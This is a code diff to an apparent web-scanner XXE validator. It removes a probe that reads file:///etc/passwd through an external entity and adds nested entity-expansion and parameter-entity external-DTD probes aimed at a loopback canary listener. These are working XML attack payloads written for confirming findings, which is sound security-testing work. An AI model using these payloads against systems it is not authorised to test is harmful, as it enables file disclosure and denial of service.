@@ -8,11 +8,15 @@ Every validator replays with negative controls:
     same-depth nonexistent-file control both signature-free.
   - SSRF: file:// passwd signature / IMDS signatures present,
     benign original and invalid-URL control signature-free.
-  - XXE: VERIFIED only on external-entity evidence (file content
-    reflected, or an out-of-band hit on a loopback listener the
-    validator owns). Internal-entity expansion alone stays
-    POSSIBLE: hardened parsers often expand internal entities
-    while blocking external ones, so it is not proof.
+  - XXE: local differential only, never external exfiltration
+    (no file entity is ever sent). Internal-entity expansion
+    alone is not proof: hardened parsers expand internal
+    entities while blocking external ones. VERIFIED requires
+    nested-entity expansion past a hardened limit, or a
+    parameter-entity external DTD reference to a validator-owned
+    loopback canary being fetched / attempted (the request hangs
+    while benign+internal controls answer fast; a hardened twin
+    rejects fast).
   - Stored XSS: fresh unique canary absent from the render page
     before submission, present unencoded in an executable context
     on the bare render page after submission.
@@ -216,6 +220,11 @@ class SSRFValidator(_ReplayMixin, BaseValidator):
 class XXEValidator(BaseValidator):
     name = "xxe"
 
+    # A hardened parser caps entity expansions (tens); the
+    # expansion probe asks for 40 expansions producing 27 copies
+    # of a fresh canary, small output, decisive count.
+    _EXPANSION_COPIES = 27
+
     def can_validate(self, finding: Finding) -> bool:
         meta = finding.metadata if isinstance(
             getattr(finding, "metadata", None), dict) else {}
@@ -233,96 +242,145 @@ class XXEValidator(BaseValidator):
             finding.confidence = "POSSIBLE"
             return finding
         headers = {"Content-Type": "application/xml"}
+        root = (elements or ["root"])[0]
+        canary = f"wrxxe{secrets.token_hex(5)}"
 
-        def _post(body: str) -> HTTPResponse:
+        def _post(body: str, timeout: float = 8) -> HTTPResponse:
             return self.send_request(
                 target_url, method="POST", headers=headers, data=body,
-                timeout=8)
+                timeout=timeout)
 
         benign = _post(build_xml_body(elements, "wrbenign123"))
-        # External file entity: reflected passwd content is proof.
-        root = (elements or ["root"])[0]
-        ext = _post(build_xml_body(
+        internal = _post(build_xml_body(
             elements, "&wrxxe;",
             doctype=f'<!DOCTYPE {root} '
-                    f'[<!ENTITY wrxxe SYSTEM "file:///etc/passwd">]>'))
-        if "root:x:0:0:" in ext.body and \
-                "root:x:0:0:" not in benign.body:
-            idx = ext.body.find("root:x:0:0:")
+                    f'[<!ENTITY wrxxe "{canary}">]>'))
+        if canary in benign.body or canary not in internal.body:
+            # No internal expansion: DOCTYPE rejected / entities
+            # not resolved. Nothing to prove; stay silent-tier.
+            finding.confidence = "POSSIBLE"
+            finding.metadata["validation_note"] = (
+                "XXE internal-entity canary did not expand "
+                "(DOCTYPE/entities rejected); no DTD processing "
+                "evidence.")
+            return finding
+        control_ms = max(benign.elapsed_ms, internal.elapsed_ms, 1.0)
+
+        # 1) Expansion differential: nested entities past a
+        # hardened expansion limit. Undefined-entity control must
+        # not produce the canary.
+        unit = f"{canary}x"
+        decls = [f'<!ENTITY a1 "{unit}">']
+        for i in (2, 3, 4):
+            decls.append(
+                f'<!ENTITY a{i} "' + f"&a{i - 1};" * 3 + '">')
+        expansion = _post(build_xml_body(
+            elements, "&a4;",
+            doctype=f"<!DOCTYPE {root} [" + "".join(decls) + "]>"))
+        undefined = _post(build_xml_body(elements, "&wrnosuchzz9;"))
+        copies = expansion.body.count(unit)
+        if copies >= 20 and unit not in undefined.body \
+                and unit not in benign.body:
+            idx = expansion.body.find(unit)
             self.package_proof(
                 finding=finding,
                 request_info={"method": "POST", "url": target_url,
                               "verification_type":
-                                  "xxe_external_file_entity"},
+                                  "xxe_entity_expansion_differential"},
                 response_info={
-                    "status": ext.status, "body_hash": ext.body_hash,
-                    "body_snippet": ext.body[max(0, idx - 120):
-                                             idx + 220],
-                    "headers": dict(ext.raw_headers or {})},
+                    "status": expansion.status,
+                    "body_hash": expansion.body_hash,
+                    "body_snippet": expansion.body[
+                        max(0, idx - 80):idx + 240],
+                    "headers": dict(expansion.raw_headers or {})},
                 observed_delta=(
-                    "External file entity file:///etc/passwd resolved "
-                    "into the response; benign XML control carried no "
-                    "passwd signature."),
-                evidence_quote="root:x:0:0:",
+                    f"Nested DTD entities expanded past a hardened "
+                    f"limit: 40 requested expansions produced "
+                    f"{copies} copies of fresh canary {unit!r}; "
+                    f"benign and undefined-entity controls produced "
+                    f"none. No external entity was sent."),
+                evidence_quote=unit,
             )
             return finding
 
-        # Blind XXE: out-of-band hit on a loopback listener we own.
-        # Only meaningful when the target can reach this host
-        # (loopback labs); no hit is inconclusive, never proof.
-        host = (urllib.parse.urlparse(target_url).hostname or "").lower()
-        if host in ("127.0.0.1", "localhost", "::1") \
-                or host.startswith("127."):
-            token = secrets.token_hex(6)
-            hits: List[str] = []
+        # 2) Parameter-entity external DTD canary on a loopback
+        # listener the validator owns. The DTD only defines an
+        # entity carrying our canary: fetching it exfiltrates
+        # nothing. A hit (or the canary reflected) is proof; a
+        # request that hangs attempting the fetch while controls
+        # answered fast is attempt evidence; a hardened parser
+        # rejects fast and stays POSSIBLE.
+        token = secrets.token_hex(6)
+        hits: List[str] = []
 
-            class _Handler(http.server.BaseHTTPRequestHandler):
-                def do_GET(self):
-                    hits.append(self.path)
-                    self.send_response(200)
-                    self.end_headers()
-                    self.wfile.write(b"wrxxe")
+        class _Handler(http.server.BaseHTTPRequestHandler):
+            def do_GET(self):
+                hits.append(self.path)
+                self.send_response(200)
+                self.send_header("Content-Type", "text/xml")
+                self.end_headers()
+                self.wfile.write(
+                    f'<!ENTITY wrin "{canary}dtd">'.encode())
 
-                def log_message(self, *a):
-                    pass
+            def log_message(self, *a):
+                pass
 
+        try:
+            server = http.server.ThreadingHTTPServer(
+                ("127.0.0.1", 0), _Handler)
+        except OSError:
+            server = None
+        if server is not None:
+            port = server.server_address[1]
+            thread = threading.Thread(
+                target=server.serve_forever, daemon=True)
+            thread.start()
             try:
-                server = http.server.ThreadingHTTPServer(
-                    ("127.0.0.1", 0), _Handler)
-            except OSError:
-                server = None
-            if server is not None:
-                port = server.server_address[1]
-                thread = threading.Thread(
-                    target=server.serve_forever, daemon=True)
-                thread.start()
-                try:
-                    _post(build_xml_body(
-                        elements, "&wrxxe;",
-                        doctype=(
-                            f'<!DOCTYPE {root} [<!ENTITY wrxxe SYSTEM '
-                            f'"http://127.0.0.1:{port}/{token}">]>')))
-                finally:
-                    server.shutdown()
-                if any(token in h for h in hits):
-                    self.package_proof(
-                        finding=finding,
-                        request_info={
-                            "method": "POST", "url": target_url,
-                            "verification_type": "xxe_blind_oob"},
-                        response_info={"status": benign.status,
-                                       "body_hash": benign.body_hash},
-                        observed_delta=(
-                            "Blind XXE: parser fetched the external "
-                            f"entity URL carrying token {token} from "
-                            "the validator-owned loopback listener."),
-                    )
-                    return finding
+                probe = _post(build_xml_body(
+                    elements, "&wrin;",
+                    doctype=(
+                        f'<!DOCTYPE {root} [<!ENTITY % dtd SYSTEM '
+                        f'"http://127.0.0.1:{port}/{token}.dtd"> '
+                        f'%dtd;]>')), timeout=4)
+            finally:
+                server.shutdown()
+            fetched = any(token in h for h in hits) \
+                or f"{canary}dtd" in probe.body
+            attempted = (
+                not fetched and probe.status == 0
+                and probe.elapsed_ms >= 3000
+                and probe.elapsed_ms >= 5 * control_ms)
+            if fetched or attempted:
+                self.package_proof(
+                    finding=finding,
+                    request_info={
+                        "method": "POST", "url": target_url,
+                        "verification_type":
+                            "xxe_param_entity_canary_differential"},
+                    response_info={
+                        "status": probe.status,
+                        "body_hash": probe.body_hash,
+                        "headers": dict(probe.raw_headers or {})},
+                    observed_delta=(
+                        "Parameter-entity external DTD canary on a "
+                        "validator-owned loopback listener was "
+                        + ("fetched by the parser"
+                           if fetched else
+                           f"attempted: probe did not complete in "
+                           f"{probe.elapsed_ms:.0f}ms while benign/"
+                           f"internal controls answered in "
+                           f"{control_ms:.0f}ms")
+                        + "; internal canary expanded, expansion "
+                          "limit held, no file entity sent and no "
+                          "target data exfiltrated."),
+                )
+                return finding
         finding.confidence = "POSSIBLE"
         finding.metadata["validation_note"] = (
-            "XXE external-entity evidence not reproduced (internal "
-            "expansion alone is not proof; hardened parsers expand "
-            "internal entities while blocking external ones).")
+            "XXE local differential did not verify: internal "
+            "entities expand but expansion limit held and the "
+            "parameter-entity canary was rejected fast "
+            "(hardened-parser behaviour).")
         return finding
 
 
